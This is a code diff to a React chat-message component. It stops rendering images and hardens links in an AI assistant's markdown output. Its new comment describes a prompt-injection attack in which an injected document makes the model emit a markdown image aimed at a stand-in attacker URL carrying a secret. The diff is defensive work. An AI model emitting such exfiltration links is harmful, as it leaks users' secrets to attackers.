@@ -36,8 +36,17 @@ export default function MessageBubble({ message, pending }: Props) {
   return (
     <div className="msg assistant">
       {pending && <span className="typing" aria-label="Assistant is typing"><i /><i /><i /></span>}
-      {/* Raw HTML is intentionally not rendered (no rehype-raw). */}
-      <ReactMarkdown remarkPlugins={[remarkGfm]} rehypePlugins={[rehypeHighlight]} components={{ pre: CodeBlock }}>
+      {/* Raw HTML is not rendered (no rehype-raw). Images are dropped: a prompt-injected document could make the
+          model emit ![](https://attacker/?q=<secret>), and the browser would send that request on render. */}
+      <ReactMarkdown
+        remarkPlugins={[remarkGfm]}
+        rehypePlugins={[rehypeHighlight]}
+        disallowedElements={["img"]}
+        components={{
+          pre: CodeBlock,
+          a: ({ node: _node, ...props }) => <a {...props} target="_blank" rel="noopener noreferrer" />,
+        }}
+      >
         {message.content}
       </ReactMarkdown>
       {message.error && <div className="msg-error">⚠ {message.error}</div>}
